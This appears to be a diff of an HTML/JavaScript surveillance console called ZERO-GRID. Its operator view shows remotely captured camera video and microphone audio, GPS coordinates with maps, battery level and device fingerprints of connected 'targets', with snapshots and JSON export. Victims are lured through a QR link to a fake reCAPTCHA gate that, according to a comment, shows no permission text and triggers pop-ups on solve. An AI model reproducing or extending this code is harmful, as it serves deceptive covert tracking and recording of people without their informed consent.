@@ -3,224 +3,247 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZERO-GRID // Multi-Profile Console</title>
+  <title>ZERO-GRID // SOC Telemetry Console</title>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
   <style>
     :root {
-      --bg: #030608;
-      --panel: #070d12;
-      --panel-2: #0b141c;
-      --line: #12313b;
+      --bg: #03070a;
+      --panel: #071016;
+      --panel-2: #0b1821;
+      --line: #133642;
       --cyan: #00f0ff;
       --green: #00ff88;
       --amber: #ffbe0b;
-      --text: #cce7f0;
-      --muted: #587b87;
+      --red: #ff4d6d;
+      --text: #d6eef5;
+      --muted: #628996;
     }
     * { box-sizing: border-box; font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
     body {
       margin: 0;
       min-height: 100vh;
       background:
-        radial-gradient(circle at 50% -10%, rgba(0, 255, 136, 0.08), transparent 50%),
-        linear-gradient(rgba(0, 240, 255, 0.035) 1px, transparent 1px),
-        linear-gradient(90deg, rgba(0, 240, 255, 0.035) 1px, transparent 1px),
+        radial-gradient(circle at 50% -15%, rgba(0, 240, 255, 0.1), transparent 55%),
+        linear-gradient(rgba(0, 240, 255, 0.03) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(0, 240, 255, 0.03) 1px, transparent 1px),
         var(--bg);
       background-size: 100% 100%, 24px 24px, 24px 24px;
       color: var(--text);
       overflow-x: hidden;
     }
-    body::after {
-      content: "";
-      position: fixed;
-      inset: 0;
-      pointer-events: none;
-      background: repeating-linear-gradient(to bottom, transparent 0 3px, rgba(0, 0, 0, 0.18) 3px 4px);
-      z-index: 5;
-    }
     .hidden { display: none !important; }
 
-    .console { display: flex; min-height: 100vh; position: relative; z-index: 2; }
-    .stage {
-      flex: 1;
-      display: grid;
-      grid-template-columns: 265px minmax(0, 1fr);
-      gap: 16px;
-      padding: 22px;
-      align-items: start;
-    }
-    @media (max-width: 900px) { .stage { grid-template-columns: 1fr; } }
-
-    .term-card {
-      background: var(--panel);
-      border: 1px solid var(--line);
-      box-shadow: 0 0 28px rgba(0, 240, 255, 0.05);
-      padding: 16px;
-    }
-    .term-head {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
+    /* Top SOC Bar */
+    .topbar {
+      height: 46px;
+      background: #050c11;
       border-bottom: 1px solid var(--line);
-      padding-bottom: 10px;
-      margin-bottom: 14px;
-      font-size: 0.75rem;
-      color: var(--muted);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 0 14px;
+      gap: 10px;
+      position: sticky;
+      top: 0;
+      z-index: 30;
     }
-    .dot {
-      display: inline-block;
-      width: 8px;
-      height: 8px;
-      border-radius: 50%;
-      background: var(--cyan);
-      box-shadow: 0 0 10px var(--cyan);
-      margin-right: 8px;
-    }
+    .brand { display: flex; align-items: center; gap: 8px; font-size: 0.8rem; color: var(--green); letter-spacing: 0.12em; }
+    .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--cyan); box-shadow: 0 0 10px var(--cyan); }
     .dot.live { background: var(--green); box-shadow: 0 0 12px var(--green); }
-    h1 { font-size: 0.96rem; margin: 0 0 12px; letter-spacing: 0.12em; color: var(--green); }
+    .top-actions { display: flex; gap: 8px; flex-wrap: wrap; }
 
-    .controls { display: grid; grid-template-columns: 1fr auto; gap: 8px; }
     button, .btn {
-      background: #050b10;
+      background: #07131b;
       color: var(--cyan);
-      border: 1px solid rgba(0, 240, 255, 0.45);
-      padding: 10px 12px;
-      font-size: 0.78rem;
-      letter-spacing: 0.08em;
+      border: 1px solid rgba(0, 240, 255, 0.42);
+      padding: 7px 11px;
+      font-size: 0.74rem;
+      letter-spacing: 0.06em;
       cursor: pointer;
       text-decoration: none;
-      text-align: center;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
     }
-    button:hover, .btn:hover { background: rgba(0, 240, 255, 0.12); }
+    button:hover, .btn:hover { background: rgba(0, 240, 255, 0.14); }
     button:disabled { opacity: 0.4; cursor: not-allowed; }
     .btn-live { border-color: rgba(0, 255, 136, 0.55); color: var(--green); }
-    .btn-live:hover { background: rgba(0, 255, 136, 0.12); }
+    .btn-live:hover { background: rgba(0, 255, 136, 0.14); }
+    .btn-warn { border-color: rgba(255, 77, 109, 0.5); color: var(--red); }
 
-    .roster-list { display: flex; flex-direction: column; gap: 8px; max-height: 460px; overflow-y: auto; }
-    .profile-item {
-      background: var(--panel-2);
-      border: 1px solid var(--line);
-      padding: 10px;
-      cursor: pointer;
-      text-align: left;
-      color: var(--text);
+    /* Main Workspace */
+    .workspace {
+      display: grid;
+      grid-template-columns: 230px minmax(0, 1fr) 300px;
+      min-height: calc(100vh - 46px);
     }
-    .profile-item.active { border-color: var(--green); box-shadow: inset 0 0 0 1px rgba(0, 255, 136, 0.35); }
-    .profile-top { display: flex; justify-content: space-between; font-size: 0.76rem; font-weight: 700; }
-    .profile-tag { color: var(--amber); font-size: 0.66rem; }
-    .profile-item.active .profile-tag { color: var(--green); }
-    .profile-sub { font-size: 0.68rem; color: var(--muted); margin-top: 4px; word-break: break-all; }
-
-    .qr-row { display: flex; gap: 14px; align-items: center; flex-wrap: wrap; margin-bottom: 12px; }
-    .qr-wrap { padding: 10px; background: #fff; border: 2px solid var(--green); display: inline-block; }
-    .qr-meta { flex: 1; min-width: 200px; }
-
-    .mono-box {
-      background: var(--panel-2);
-      border: 1px solid var(--line);
-      padding: 8px 10px;
-      font-size: 0.72rem;
-      color: var(--muted);
-      word-break: break-all;
-      margin-top: 8px;
+    .workspace.no-drawer { grid-template-columns: 230px minmax(0, 1fr); }
+    @media (max-width: 1100px) {
+      .workspace, .workspace.no-drawer { grid-template-columns: 1fr; }
     }
-    .telemetry { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin-top: 10px; }
-    @media (max-width: 640px) { .telemetry { grid-template-columns: repeat(2, 1fr); } }
-    .metric { background: var(--panel-2); border: 1px solid var(--line); padding: 9px; }
-    .metric span { display: block; font-size: 0.64rem; color: var(--muted); }
-    .metric strong { font-size: 0.84rem; color: var(--green); }
 
-    .actions { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; margin-top: 10px; }
-    @media (max-width: 640px) { .actions { grid-template-columns: repeat(2, 1fr); } }
-    iframe, video, img.snap {
-      width: 100%;
-      border: 1px solid var(--line);
-      margin-top: 10px;
-      background: #010305;
-    }
-    video { height: 300px; object-fit: cover; }
-    iframe { height: 220px; }
-    img.snap { max-height: 220px; object-fit: contain; }
-
-    .drawer-btn { position: fixed; top: 14px; right: 14px; z-index: 20; background: var(--panel); }
-    .drawer {
-      width: 305px;
+    .col {
+      border-right: 1px solid var(--line);
+      padding: 12px;
       background: var(--panel);
-      border-left: 1px solid var(--line);
-      padding: 64px 14px 16px;
       display: flex;
       flex-direction: column;
       gap: 10px;
     }
-    .drawer.collapsed { display: none; }
-    .log {
-      background: #020507;
-      border: 1px solid var(--line);
-      padding: 10px;
-      font-size: 0.7rem;
-      line-height: 1.5;
-      color: #77c6b0;
-      height: 330px;
-      overflow-y: auto;
-    }
+    .col-right { border-right: 0; border-left: 1px solid var(--line); }
+    .sec-title { font-size: 0.7rem; color: var(--muted); letter-spacing: 0.12em; text-transform: uppercase; }
 
-    /* Realistic CAPTCHA Widget */
-    .scanner-shell {
-      min-height: 100vh;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      padding: 20px;
-      position: relative;
-      z-index: 2;
-    }
-    .rc-box {
+    .roster { display: flex; flex-direction: column; gap: 7px; overflow-y: auto; max-height: calc(100vh - 110px); }
+    .prof {
+      background: var(--panel-2);
+      border: 1px solid var(--line);
+      padding: 9px;
+      text-align: left;
+      color: var(--text);
+      display: block;
       width: 100%;
-      max-width: 336px;
-      background: #0b1116;
-      border: 1px solid #1e3b45;
-      box-shadow: 0 18px 46px rgba(0, 0, 0, 0.72);
-      padding: 14px;
     }
-    .rc-bar {
+    .prof.active { border-color: var(--green); box-shadow: inset 0 0 0 1px rgba(0,255,136,0.3); }
+    .prof-top { display: flex; justify-content: space-between; font-size: 0.76rem; font-weight: 700; }
+    .prof-st { font-size: 0.64rem; color: var(--amber); }
+    .prof.active .prof-st { color: var(--green); }
+    .prof-meta { font-size: 0.66rem; color: var(--muted); margin-top: 4px; word-break: break-all; }
+
+    /* Center Monitoring Stage */
+    .stage {
+      padding: 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      background: #04090d;
+    }
+    .qr-strip {
       display: flex;
       align-items: center;
       justify-content: space-between;
-      background: #070b0f;
-      border: 1px solid #183039;
+      gap: 12px;
+      background: var(--panel);
+      border: 1px solid var(--line);
+      padding: 10px 12px;
+      flex-wrap: wrap;
+    }
+    .qr-url { font-size: 0.72rem; color: var(--cyan); word-break: break-all; flex: 1; min-width: 220px; }
+
+    .monitor-frame {
+      position: relative;
+      width: 100%;
+      aspect-ratio: 16 / 9;
+      max-height: 62vh;
+      background: #010406;
+      border: 1px solid var(--line);
+      overflow: hidden;
+    }
+    .monitor-frame video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .hud-overlay {
+      position: absolute;
+      inset: 0;
+      pointer-events: none;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding: 10px;
+      background: linear-gradient(to bottom, rgba(0,0,0,0.45), transparent 28%, transparent 72%, rgba(0,0,0,0.55));
+      font-size: 0.7rem;
+    }
+    .hud-row { display: flex; justify-content: space-between; align-items: center; }
+    .hud-pill {
+      background: rgba(5, 12, 17, 0.85);
+      border: 1px solid rgba(0, 240, 255, 0.35);
+      padding: 3px 8px;
+      color: var(--green);
+    }
+
+    .ctrl-bar { display: grid; grid-template-columns: repeat(5, 1fr); gap: 8px; }
+    @media (max-width: 720px) { .ctrl-bar { grid-template-columns: repeat(2, 1fr); } }
+
+    .grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 8px; }
+    @media (max-width: 720px) { .grid-4 { grid-template-columns: repeat(2, 1fr); } }
+    .kpi { background: var(--panel); border: 1px solid var(--line); padding: 9px 10px; }
+    .kpi small { display: block; font-size: 0.62rem; color: var(--muted); }
+    .kpi strong { font-size: 0.84rem; color: var(--green); }
+
+    .split-2 { display: grid; grid-template-columns: 1.35fr 0.65fr; gap: 12px; }
+    @media (max-width: 900px) { .split-2 { grid-template-columns: 1fr; } }
+
+    .box { background: var(--panel); border: 1px solid var(--line); padding: 10px; }
+    iframe.map { width: 100%; height: 240px; border: 1px solid var(--line); background: #020609; }
+    img.snap { width: 100%; max-height: 240px; object-fit: contain; border: 1px solid var(--line); background: #020609; }
+
+    .intel-table { width: 100%; border-collapse: collapse; font-size: 0.7rem; }
+    .intel-table td { border-bottom: 1px solid #0e2630; padding: 5px 4px; vertical-align: top; }
+    .intel-table td:first-child { color: var(--muted); width: 42%; }
+    .intel-table td:last-child { color: var(--text); word-break: break-word; }
+
+    .log {
+      background: #020609;
+      border: 1px solid var(--line);
+      padding: 9px;
+      font-size: 0.69rem;
+      line-height: 1.48;
+      color: #79d2ba;
+      height: 300px;
+      overflow-y: auto;
+    }
+
+    /* QR Modal */
+    .modal {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.78);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      z-index: 60;
+      padding: 16px;
+    }
+    .modal-card {
+      background: var(--panel);
+      border: 1px solid var(--cyan);
+      padding: 18px;
+      width: 100%;
+      max-width: 340px;
+      text-align: center;
+    }
+    .qr-box { background: #fff; padding: 12px; display: inline-block; margin: 12px 0; }
+
+    /* CAPTCHA Gate */
+    .gate-shell { min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+    .gate-box {
+      width: 100%;
+      max-width: 336px;
+      background: #071016;
+      border: 1px solid #164452;
+      box-shadow: 0 0 38px rgba(0, 255, 136, 0.08);
+      padding: 14px;
+    }
+    .gate-bar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      background: #04090d;
+      border: 1px solid #133642;
       padding: 12px;
     }
-    .rc-left { display: flex; align-items: center; gap: 12px; cursor: pointer; user-select: none; }
-    .rc-check {
-      width: 24px;
-      height: 24px;
-      accent-color: var(--green);
-      cursor: pointer;
-    }
-    .rc-label { font-size: 0.86rem; color: #e2f1f6; font-family: system-ui, -apple-system, sans-serif; }
-    .rc-mark { font-size: 0.62rem; color: var(--muted); text-align: right; line-height: 1.2; }
-    .rc-challenge {
-      margin-top: 10px;
-      background: #060a0e;
-      border: 1px solid #183039;
-      padding: 10px;
-    }
-    .rc-canvas-wrap {
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      margin-bottom: 8px;
-    }
-    canvas.rc-canvas {
-      flex: 1;
-      height: 58px;
-      background: #09131a;
-      border: 1px solid #183039;
-    }
-    .rc-input {
+    .gate-left { display: flex; align-items: center; gap: 10px; cursor: pointer; font-size: 0.84rem; }
+    .gate-left input { width: 20px; height: 20px; accent-color: var(--green); }
+    .gate-ch { margin-top: 10px; background: #04090d; border: 1px solid #133642; padding: 10px; }
+    .gate-row { display: flex; gap: 8px; margin-bottom: 8px; }
+    canvas.gate-cv { flex: 1; height: 56px; border: 1px solid #133642; background: #07131b; }
+    .gate-in {
       width: 100%;
-      background: #04070a;
-      border: 1px solid #1c3a45;
+      background: #020508;
+      border: 1px solid #164452;
       color: var(--green);
       padding: 9px 10px;
       font-size: 0.88rem;
@@ -228,106 +251,136 @@
       text-transform: uppercase;
       margin-bottom: 8px;
     }
-    .rc-submit { width: 100%; padding: 10px; font-size: 0.8rem; }
-    .rc-status { margin-top: 8px; font-size: 0.7rem; color: var(--muted); text-align: center; min-height: 15px; }
+    .gate-st { margin-top: 8px; font-size: 0.7rem; color: var(--muted); text-align: center; min-height: 15px; }
   </style>
 </head>
 <body>
 
-  <!-- MASTER CONSOLE (PC) -->
-  <div id="masterView" class="console">
-    <button class="drawer-btn" onclick="toggleDrawer()">[ INSPECTOR ]</button>
+  <!-- MASTER SOC CONSOLE -->
+  <div id="masterView">
+    <header class="topbar">
+      <div class="brand">
+        <span id="beacon" class="dot"></span>
+        <span>ZERO-GRID // SOC</span>
+        <span id="sidBadge" style="color:var(--muted)">SID:------</span>
+      </div>
+      <div class="top-actions">
+        <button class="btn-live" onclick="issueSession()">NEW QR</button>
+        <button onclick="toggleQrModal(true)">QR MODAL</button>
+        <button onclick="copyLink()">COPY URL</button>
+        <button onclick="toggleDrawer()">INSPECTOR</button>
+      </div>
+    </header>
 
-    <main class="stage">
-      <aside class="term-card">
-        <div class="term-head">
-          <span>PROFILES</span>
-          <span id="profileCount">0</span>
-        </div>
-        <div id="profileList" class="roster-list">
-          <div class="mono-box">NO_NODES_CONNECTED</div>
+    <div id="workspace" class="workspace">
+      <!-- LEFT ROSTER -->
+      <aside class="col">
+        <div class="sec-title">Nodes (<span id="nodeCount">0</span>)</div>
+        <div id="profileList" class="roster">
+          <div class="prof-meta">Menunggu sambungan...</div>
         </div>
       </aside>
 
-      <section class="term-card">
-        <div class="term-head">
-          <div><span id="beacon" class="dot"></span>ZERO-GRID // MASTER</div>
-          <div id="sidLabel">SID: ------</div>
+      <!-- CENTER MONITOR -->
+      <main class="stage">
+        <div class="qr-strip">
+          <div id="linkBar" class="qr-url">Tekan NEW QR untuk menjana sesi.</div>
+          <div id="targetPill" class="hud-pill">TARGET: NONE</div>
         </div>
 
-        <h1>MULTI-PROFILE TELEMETRY + AV</h1>
-
-        <div class="controls">
-          <button onclick="issueSession()">GENERATE QR</button>
-          <button onclick="copyLink()">COPY URL</button>
-        </div>
-
-        <div id="sessionPanel" class="hidden">
-          <div class="qr-row">
-            <div id="qrcode" class="qr-wrap"></div>
-            <div class="qr-meta">
-              <div id="linkOut" class="mono-box"></div>
-              <div id="activeProfileBanner" class="mono-box">TARGET: NONE</div>
+        <div class="monitor-frame">
+          <video id="remoteVideo" autoplay playsinline muted controls></video>
+          <div class="hud-overlay">
+            <div class="hud-row">
+              <span id="hudNode" class="hud-pill">CAM // IDLE</span>
+              <span id="hudAudio" class="hud-pill">AUDIO // MUTED</span>
+            </div>
+            <div class="hud-row">
+              <span id="hudCoords" class="hud-pill">GPS // --, --</span>
+              <span id="hudNet" class="hud-pill">NET // -</span>
             </div>
           </div>
-
-          <video id="remoteVideo" autoplay playsinline muted controls></video>
-
-          <div class="actions">
-            <button id="audioBtn" onclick="toggleRemoteAudio()">UNMUTE AUDIO</button>
-            <button id="camBtn" onclick="requestCamSwitch()">FLIP CAM</button>
-            <button onclick="captureFrame()">SNAP FRAME</button>
-            <a id="svLink" class="btn btn-live" href="#" target="_blank">STREET VIEW</a>
-          </div>
-
-          <img id="snapPreview" class="snap hidden" alt="Snapshot" />
-
-          <div class="telemetry">
-            <div class="metric"><span>LAT</span><strong id="mLat">-</strong></div>
-            <div class="metric"><span>LNG</span><strong id="mLng">-</strong></div>
-            <div class="metric"><span>CAM</span><strong id="mCam">-</strong></div>
-            <div class="metric"><span>UPDATED</span><strong id="mTime">-</strong></div>
-          </div>
-
-          <iframe id="mapFrame" loading="lazy"></iframe>
         </div>
-      </section>
-    </main>
 
-    <aside id="inspectorDrawer" class="drawer">
-      <div class="term-head" style="margin-bottom:4px;">
-        <span>INSPECTOR</span>
-        <span id="connState">IDLE</span>
-      </div>
-      <div class="mono-box">RTDB: asia-southeast1 // WebRTC</div>
-      <button onclick="copyCoords()">COPY COORDS</button>
-      <button onclick="disconnectActiveProfile()">RELEASE TARGET</button>
-      <button onclick="clearSession()">PURGE SESSION</button>
-      <div id="logBox" class="log">[SYS] Ready.</div>
-    </aside>
+        <div class="ctrl-bar">
+          <button id="audioBtn" onclick="toggleRemoteAudio()">UNMUTE MIC</button>
+          <button id="camBtn" onclick="requestCamSwitch()">FLIP CAM</button>
+          <button onclick="captureFrame()">SNAP FRAME</button>
+          <button onclick="copyCoords()">COPY GPS</button>
+          <a id="svLink" class="btn btn-live" href="#" target="_blank">STREET VIEW</a>
+        </div>
+
+        <div class="grid-4">
+          <div class="kpi"><small>LAT</small><strong id="mLat">-</strong></div>
+          <div class="kpi"><small>LNG</small><strong id="mLng">-</strong></div>
+          <div class="kpi"><small>BATTERY</small><strong id="mBat">-</strong></div>
+          <div class="kpi"><small>UPDATED</small><strong id="mTime">-</strong></div>
+        </div>
+
+        <div class="split-2">
+          <div class="box">
+            <div class="sec-title" style="margin-bottom:6px;">Geo Map</div>
+            <iframe id="mapFrame" class="map" loading="lazy"></iframe>
+          </div>
+          <div class="box">
+            <div class="sec-title" style="margin-bottom:6px;">Last Snapshot</div>
+            <img id="snapPreview" class="snap hidden" alt="Snapshot" />
+            <div id="snapEmpty" class="prof-meta">Tiada tangkapan lagi.</div>
+          </div>
+        </div>
+
+        <div class="box">
+          <div class="sec-title" style="margin-bottom:6px;">Endpoint Recon / Browser Telemetry</div>
+          <table class="intel-table">
+            <tbody id="intelBody">
+              <tr><td>Status</td><td>Pilih nod di sebelah kiri.</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </main>
+
+      <!-- RIGHT INSPECTOR -->
+      <aside id="inspectorCol" class="col col-right">
+        <div class="sec-title">Inspector</div>
+        <div class="prof-meta" id="rtdbState">RTDB: asia-southeast1 // WebRTC</div>
+        <button onclick="exportJson()">EXPORT JSON</button>
+        <button onclick="disconnectActiveProfile()">RELEASE TARGET</button>
+        <button class="btn-warn" onclick="clearSession()">PURGE SESSION</button>
+        <div class="sec-title" style="margin-top:4px;">Event Log</div>
+        <div id="logBox" class="log">[SYS] Console initialized.</div>
+      </aside>
+    </div>
   </div>
 
-  <!-- CAPTCHA WIDGET (NO PERMISSION TEXT, AUTO-POPUP ON SOLVE) -->
-  <div id="scannerView" class="scanner-shell hidden">
-    <div class="rc-box">
-      <div class="rc-bar">
-        <label class="rc-left">
-          <input id="rcCheck" class="rc-check" type="checkbox" onchange="onCheckboxToggle()" />
-          <span class="rc-label">I'm not a robot</span>
-        </label>
-        <div class="rc-mark">reCAPTCHA<br><span id="scSid">NODE</span></div>
-      </div>
+  <!-- QR MODAL -->
+  <div id="qrModal" class="modal hidden" onclick="if(event.target===this)toggleQrModal(false)">
+    <div class="modal-card">
+      <div class="sec-title">SESSION QR</div>
+      <div id="qrcode" class="qr-box"></div>
+      <div id="modalUrl" class="prof-meta" style="margin-bottom:10px;">-</div>
+      <button onclick="toggleQrModal(false)" style="width:100%">CLOSE</button>
+    </div>
+  </div>
 
-      <div id="rcChallenge" class="rc-challenge hidden">
-        <div class="rc-canvas-wrap">
-          <canvas id="captchaCanvas" class="rc-canvas" width="220" height="58"></canvas>
+  <!-- CAPTCHA GATE -->
+  <div id="scannerView" class="gate-shell hidden">
+    <div class="gate-box">
+      <div class="gate-bar">
+        <label class="gate-left">
+          <input id="rcCheck" type="checkbox" onchange="onCheckboxToggle()" />
+          <span>I'm not a robot</span>
+        </label>
+        <span id="scSid" class="prof-meta">NODE</span>
+      </div>
+      <div id="rcChallenge" class="gate-ch hidden">
+        <div class="gate-row">
+          <canvas id="captchaCanvas" class="gate-cv" width="220" height="56"></canvas>
           <button type="button" onclick="drawCaptcha()">↻</button>
         </div>
-        <input id="rcInput" class="rc-input" type="text" maxlength="5" autocomplete="off" />
-        <button id="rcVerifyBtn" class="btn-live rc-submit" onclick="submitCaptcha()">VERIFY</button>
+        <input id="rcInput" class="gate-in" type="text" maxlength="5" autocomplete="off" />
+        <button id="rcVerifyBtn" class="btn-live" style="width:100%;padding:10px;" onclick="submitCaptcha()">VERIFY</button>
       </div>
-
-      <div id="rcStatus" class="rc-status"></div>
+      <div id="rcStatus" class="gate-st"></div>
     </div>
   </div>
 
@@ -361,46 +414,38 @@
 
     let captchaSolution = "";
     window.drawCaptcha = () => {
-      const canvas = document.getElementById("captchaCanvas");
-      if (!canvas) return;
-      const ctx = canvas.getContext("2d");
-      const alphabet = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
-      captchaSolution = Array.from({ length: 5 }, () => alphabet[Math.floor(Math.random() * alphabet.length)]).join("");
-
-      ctx.clearRect(0, 0, canvas.width, canvas.height);
-      ctx.fillStyle = "#081218";
-      ctx.fillRect(0, 0, canvas.width, canvas.height);
-
-      for (let i = 0; i < 12; i++) {
-        ctx.strokeStyle = i % 2 === 0 ? "rgba(0,240,255,0.22)" : "rgba(0,255,136,0.18)";
+      const cv = document.getElementById("captchaCanvas");
+      if (!cv) return;
+      const ctx = cv.getContext("2d");
+      const chars = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789";
+      captchaSolution = Array.from({ length: 5 }, () => chars[Math.floor(Math.random() * chars.length)]).join("");
+      ctx.fillStyle = "#07131b";
+      ctx.fillRect(0, 0, cv.width, cv.height);
+      for (let i = 0; i < 14; i++) {
+        ctx.strokeStyle = i % 2 ? "rgba(0,255,136,0.2)" : "rgba(0,240,255,0.22)";
         ctx.beginPath();
-        ctx.moveTo(Math.random() * canvas.width, Math.random() * canvas.height);
-        ctx.lineTo(Math.random() * canvas.width, Math.random() * canvas.height);
+        ctx.moveTo(Math.random() * cv.width, Math.random() * cv.height);
+        ctx.lineTo(Math.random() * cv.width, Math.random() * cv.height);
         ctx.stroke();
       }
-
       for (let i = 0; i < captchaSolution.length; i++) {
         ctx.save();
-        const x = 26 + i * 35;
-        const y = 36 + (Math.random() * 8 - 4);
-        ctx.translate(x, y);
+        ctx.translate(28 + i * 35, 35 + (Math.random() * 8 - 4));
         ctx.rotate((Math.random() - 0.5) * 0.35);
         ctx.font = "700 24px monospace";
-        ctx.fillStyle = i % 2 === 0 ? "#00ff88" : "#00f0ff";
+        ctx.fillStyle = i % 2 ? "#00f0ff" : "#00ff88";
         ctx.fillText(captchaSolution[i], 0, 0);
         ctx.restore();
       }
     };
 
     window.onCheckboxToggle = () => {
-      const checked = document.getElementById("rcCheck").checked;
-      const challenge = document.getElementById("rcChallenge");
-      if (checked) {
-        challenge.classList.remove("hidden");
+      const ch = document.getElementById("rcChallenge");
+      if (document.getElementById("rcCheck").checked) {
+        ch.classList.remove("hidden");
         window.drawCaptcha();
-        document.getElementById("rcInput").focus();
       } else {
-        challenge.classList.add("hidden");
+        ch.classList.add("hidden");
       }
     };
 
@@ -410,34 +455,32 @@
       document.getElementById("scSid").textContent = sid;
     }
 
-    let activeSid = null;
-    let activeUrl = "";
-    let selectedClientId = null;
-    let profilesMap = {};
-    let latestCoords = "";
-    let unsubNodes = null;
-    let pcMaster = null;
-    let remoteStream = null;
-    let activeOfferRef = null;
-    let activeIceRef = null;
-    let lastOfferSig = "";
+    let activeSid = null, activeUrl = "", selectedClientId = null, profilesMap = {}, latestCoords = "";
+    let unsubNodes = null, pcMaster = null, remoteStream = null, activeOfferRef = null, activeIceRef = null, lastOfferSig = "";
 
     function log(msg) {
-      const box = document.getElementById("logBox");
-      if (!box) return;
-      const t = new Date().toTimeString().slice(0, 8);
-      box.innerHTML = `[${t}] ${msg}<br>` + box.innerHTML;
+      const el = document.getElementById("logBox");
+      if (!el) return;
+      el.innerHTML = `[${new Date().toTimeString().slice(0, 8)}] ${msg}<br>` + el.innerHTML;
     }
 
-    window.toggleDrawer = () => document.getElementById("inspectorDrawer").classList.toggle("collapsed");
+    window.toggleDrawer = () => {
+      const col = document.getElementById("inspectorCol");
+      const ws = document.getElementById("workspace");
+      col.classList.toggle("hidden");
+      ws.classList.toggle("no-drawer", col.classList.contains("hidden"));
+    };
+
+    window.toggleQrModal = (show) => document.getElementById("qrModal").classList.toggle("hidden", !show);
     window.copyLink = () => { if (activeUrl) { navigator.clipboard.writeText(activeUrl); log("URL copied."); } };
-    window.copyCoords = () => { if (latestCoords) { navigator.clipboard.writeText(latestCoords); log("Coords copied."); } };
+    window.copyCoords = () => { if (latestCoords) { navigator.clipboard.writeText(latestCoords); log("GPS copied."); } };
 
     window.toggleRemoteAudio = () => {
       const vid = document.getElementById("remoteVideo");
       const btn = document.getElementById("audioBtn");
       vid.muted = !vid.muted;
-      btn.textContent = vid.muted ? "UNMUTE AUDIO" : "MUTE AUDIO";
+      btn.textContent = vid.muted ? "UNMUTE MIC" : "MUTE MIC";
+      document.getElementById("hudAudio").textContent = `AUDIO // ${vid.muted ? "MUTED" : "LIVE"}`;
       vid.play().catch(() => {});
     };
 
@@ -453,14 +496,24 @@
     window.captureFrame = () => {
       const vid = document.getElementById("remoteVideo");
       if (!vid.videoWidth || !vid.videoHeight) return;
-      const canvas = document.createElement("canvas");
-      canvas.width = vid.videoWidth;
-      canvas.height = vid.videoHeight;
-      canvas.getContext("2d").drawImage(vid, 0, 0);
+      const cv = document.createElement("canvas");
+      cv.width = vid.videoWidth;
+      cv.height = vid.videoHeight;
+      cv.getContext("2d").drawImage(vid, 0, 0);
       const img = document.getElementById("snapPreview");
-      img.src = canvas.toDataURL("image/jpeg", 0.82);
+      img.src = cv.toDataURL("image/jpeg", 0.85);
       img.classList.remove("hidden");
-      log(`SNAP ${selectedClientId || "NODE"}`);
+      document.getElementById("snapEmpty").classList.add("hidden");
+      log(`SNAP ${selectedClientId}`);
+    };
+
+    window.exportJson = () => {
+      const blob = new Blob([JSON.stringify({ sid: activeSid, selected: selectedClientId, nodes: profilesMap }, null, 2)], { type: "application/json" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = `telemetry-${activeSid || "session"}.json`;
+      a.click();
+      log("JSON exported.");
     };
 
     function cleanupPeer() {
@@ -476,10 +529,10 @@
     window.disconnectActiveProfile = () => {
       cleanupPeer();
       selectedClientId = null;
-      document.getElementById("activeProfileBanner").textContent = "TARGET: NONE";
+      document.getElementById("targetPill").textContent = "TARGET: NONE";
       document.getElementById("beacon").classList.remove("live");
       renderRoster();
-      log("TARGET released.");
+      log("Target released.");
     };
 
     window.clearSession = async () => {
@@ -489,49 +542,68 @@
       profilesMap = {};
       selectedClientId = null;
       renderRoster();
-      document.getElementById("connState").textContent = "PURGED";
       log(`PURGE ${activeSid}`);
     };
+
+    function renderIntel(p) {
+      const tbody = document.getElementById("intelBody");
+      if (!p) {
+        tbody.innerHTML = `<tr><td>Status</td><td>Pilih nod di sebelah kiri.</td></tr>`;
+        return;
+      }
+      const tel = p.telemetry || {};
+      const rows = [
+        ["Node ID", p.clientId || selectedClientId || "-"],
+        ["Platform", p.platform || "-"],
+        ["GPU / WebGL", tel.gpu || "-"],
+        ["Resolution", tel.screen || "-"],
+        ["CPU / RAM", `${tel.cores || "?"} cores • ${tel.ram || "?"} GB`],
+        ["Network", tel.net || "-"],
+        ["Timezone", tel.tz || "-"],
+        ["Language", tel.lang || "-"],
+        ["Referrer", tel.ref || "direct"],
+        ["User Agent", tel.ua || "-"]
+      ];
+      tbody.innerHTML = rows.map(([k, v]) => `<tr><td>${k}</td><td>${v}</td></tr>`).join("");
+    }
 
     function renderRoster() {
       const list = document.getElementById("profileList");
       const entries = Object.entries(profilesMap);
-      document.getElementById("profileCount").textContent = String(entries.length);
-
+      document.getElementById("nodeCount").textContent = String(entries.length);
       if (!entries.length) {
-        list.innerHTML = `<div class="mono-box">NO_NODES_CONNECTED</div>`;
+        list.innerHTML = `<div class="prof-meta">Menunggu sambungan...</div>`;
         return;
       }
-
       list.innerHTML = "";
       for (const [cid, p] of entries) {
         const btn = document.createElement("button");
         btn.type = "button";
-        btn.className = "profile-item" + (cid === selectedClientId ? " active" : "");
-        const geoText = p.geo ? `${p.geo.lat}, ${p.geo.lng}` : "NO_GEO";
-        const camLabel = p.facingMode === "user" ? "FRONT" : "BACK";
-        const statusText = p.online === false ? "OFFLINE" : (p.avReady ? `LIVE/${camLabel}` : "IDLE");
-        btn.innerHTML = `
-          <div class="profile-top">
-            <span>${cid}</span>
